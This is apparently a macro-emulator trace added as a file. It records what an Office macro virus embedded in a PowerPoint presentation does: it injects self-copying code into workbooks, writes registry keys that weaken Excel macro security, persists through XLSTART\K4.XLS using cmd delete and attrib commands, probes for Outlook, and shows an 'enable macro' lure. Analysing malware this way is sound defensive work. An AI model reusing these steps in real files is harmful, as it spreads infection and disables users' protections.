@@ -1,0 +1,72 @@
+DOC:document                                     , Load              , opened PowerPoint presentation (.pptx); container: OPC/OOXML ZIP package
+DOC:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls , Load              , embedded Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls , EmulationFlow     , VBA source flow: exact; entrypoints: Auto_Open, Workbook_Open
+VBA:ToDOLE.bas:43::delete_this_wk                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook")
+VBA:ToDOLE.bas:45::delete_this_wk                , PartialEvaluation , With Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule
+VBA:ToDOLE.bas:46::delete_this_wk                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.DeleteLines(1, Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.CountOfLines)
+VBA:ToDOLE.bas:15::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook")
+VBA:ToDOLE.bas:15::copytoworkbook                , PartialEvaluation , With Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule
+VBA:ToDOLE.bas:16::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(1, "Public WithEvents xx As Application")
+VBA:ToDOLE.bas:17::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(2, "Private Sub Workbook_open()")
+VBA:ToDOLE.bas:18::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(3, "Set xx = Application")
+VBA:ToDOLE.bas:19::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(4, "On Error Resume Next")
+VBA:ToDOLE.bas:20::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(5, "Application.DisplayAlerts = False")
+VBA:ToDOLE.bas:21::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(6, "Call do_what")
+VBA:ToDOLE.bas:22::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(7, "End Sub")
+VBA:ToDOLE.bas:23::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(8, "Private Sub xx_workbookOpen(ByVal wb As Workbook)")
+VBA:ToDOLE.bas:24::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(9, "On Error Resume Next")
+VBA:ToDOLE.bas:25::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(10, "wb.VBProject.References.AddFromGuid _")
+VBA:ToDOLE.bas:26::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(11, "GUID:=\"{0002E157-0000-0000-C000-000000000046}\", _")
+VBA:ToDOLE.bas:27::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(12, "Major:=5, Minor:=3")
+VBA:ToDOLE.bas:28::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(13, "Application.ScreenUpdating = False")
+VBA:ToDOLE.bas:29::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(14, "Application.DisplayAlerts = False")
+VBA:ToDOLE.bas:30::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(15, "copystart wb")
+VBA:ToDOLE.bas:31::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(16, "Application.ScreenUpdating = True")
+VBA:ToDOLE.bas:32::copytoworkbook                , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(17, "End Sub")
+VBA:ToDOLE.bas:8::auto_open                      , PartialEvaluation , Sheets(...)
+VBA:ToDOLE.bas:8::auto_open                      , UnresolvedValue   , host-data: Sheets(...) has no configured workbook sheet; using symbolic Sheets(...)
+VBA:ToDOLE.bas:8::auto_open                      , PartialEvaluation , IF Sheets(1).Name <> "Macro1" -> Sheets(1).Name <> "Macro1"
+VBA:ToDOLE.bas:9::auto_open                      , PartialEvaluation , Object(ThisWorkbook).Save()
+VBA:ThisWorkbook.cls:13::Workbook_open           , FullEvaluation    , On Error ResumeNext
+VBA:ToDOLE.bas:692::RestoreAfterOpen             , FullEvaluation    , On Error ResumeNext
+VBA:ToDOLE.bas:696::RestoreAfterOpen             , PartialEvaluation , FOR Each sht in Object(ThisWorkbook.Sheets)
+VBA:ToDOLE.bas:699::RestoreAfterOpen             , PartialEvaluation , Sheets(...)
+VBA:ToDOLE.bas:699::RestoreAfterOpen             , UnresolvedValue   , host-data: Sheets(...) has no configured workbook sheet; using symbolic Sheets(...)
+VBA:ToDOLE.bas:699::RestoreAfterOpen             , PartialEvaluation , Sheets(...).Range("A1:F15")
+VBA:ToDOLE.bas:699::RestoreAfterOpen             , PartialEvaluation , FOR Each rng in Sheets(...).Range("A1:F15")
+VBA:ToDOLE.bas:198::OpenDoor                     , FullEvaluation    , On Error ResumeNext
+VBA:ToDOLE.bas:200::OpenDoor                     , EnvEmulation      , CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
+VBA:ToDOLE.bas:219::WReg                         , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ToDOLE.bas:223::WReg                         , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM", 1, "REG_DWORD")
+VBA:ToDOLE.bas:219::WReg                         , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ToDOLE.bas:223::WReg                         , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level", 1, "REG_DWORD")
+VBA:ToDOLE.bas:219::WReg                         , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ToDOLE.bas:223::WReg                         , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM", 1, "REG_DWORD")
+VBA:ToDOLE.bas:219::WReg                         , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ToDOLE.bas:223::WReg                         , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level", 1, "REG_DWORD")
+VBA:ToDOLE.bas:177::Microsofthobby               , FullEvaluation    , On Error ResumeNext
+VBA:ToDOLE.bas:259::WorkbookOpen                 , FullEvaluation    , On Error GoTo { target: "WorkBookNotOpen" }
+VBA:ToDOLE.bas:260::WorkbookOpen                 , PartialEvaluation , Object(Application).Workbooks("k4.xls")
+VBA:ToDOLE.bas:260::WorkbookOpen                 , PartialEvaluation , IF Len(Application.Workbooks(WorkBookName).Name) > 0 -> Len(Application.Workbooks(WorkBookName).Name) > 0
+VBA:ToDOLE.bas:264::WorkbookOpen                 , FullEvaluation    , WorkBookNotOpen:
+VBA:ToDOLE.bas:181::Microsofthobby               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+VBA:ToDOLE.bas:181::Microsofthobby               , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c attrib -S -h \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"")
+VBA:ToDOLE.bas:182::Microsofthobby               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+VBA:ToDOLE.bas:182::Microsofthobby               , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"")
+VBA:ToDOLE.bas:183::Microsofthobby               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+VBA:ToDOLE.bas:183::Microsofthobby               , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c RD /S /Q \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"")
+VBA:ToDOLE.bas:188::Microsofthobby               , PartialEvaluation , Object(ThisWorkbook).SaveCopyAs("C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\k4.xls")
+VBA:ToDOLE.bas:274::ActionJudge                  , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ToDOLE.bas:275::ActionJudge                  , PartialEvaluation , Object(WScript.Shell).RegRead("HKEY_CLASSES_ROOT\\mailto\\shell\\open\\command\\")
+VBA:ToDOLE.bas:275::ActionJudge                  , PartialEvaluation , IF Not InStr(UCase(WshShell.RegRead("HKEY_CLASSES_ROOT\mailto\shell\open\command\")), "OUTLOOK.EXE") > 0 -> Not InStr(UCase(WshShell.RegRead("HKEY_CLASSES_ROOT\mailto\shell\open\command\")), "OUTLOOK.EXE") > 0
+VBA:ToDOLE.bas:593::if_outlook_open              , EnvEmulation      , GetObject("WinMgmts:")
+VBA:ToDOLE.bas:593::if_outlook_open              , PartialEvaluation , Object(WinMgmts:).InstancesOf("Win32_Process")
+VBA:ToDOLE.bas:595::if_outlook_open              , PartialEvaluation , FOR Each obj in Object(WinMgmts:).InstancesOf("Win32_Process")
+DOC:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls , Load              , XLM workbook loaded; entry point: Macro1!A2
+DOC:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls , EmulationFlow     , XLM flow: exact; entrypoint: Macro1!A2
+XLM:A2                                           , FullEvaluation    , ERROR(FALSE)
+XLM:A3                                           , FullEvaluation    , IF(ERROR.TYPE(RUN("Erick Bautista"))=4) -> [true]
+XLM:A4                                           , HostAction        , 	ALERT("½ûÓÃºê£¬¹Ø±Õ \n11/4/2020 2:51:29 PM\nPlease Enable Macro!",3)
+XLM:A5                                           , PartialEvaluation , 	FILE.CLOSE(false)
+XLM:A6                                           , FullEvaluation    , END.IF
+XLM:A7                                           , FullEvaluation    , RETURN()
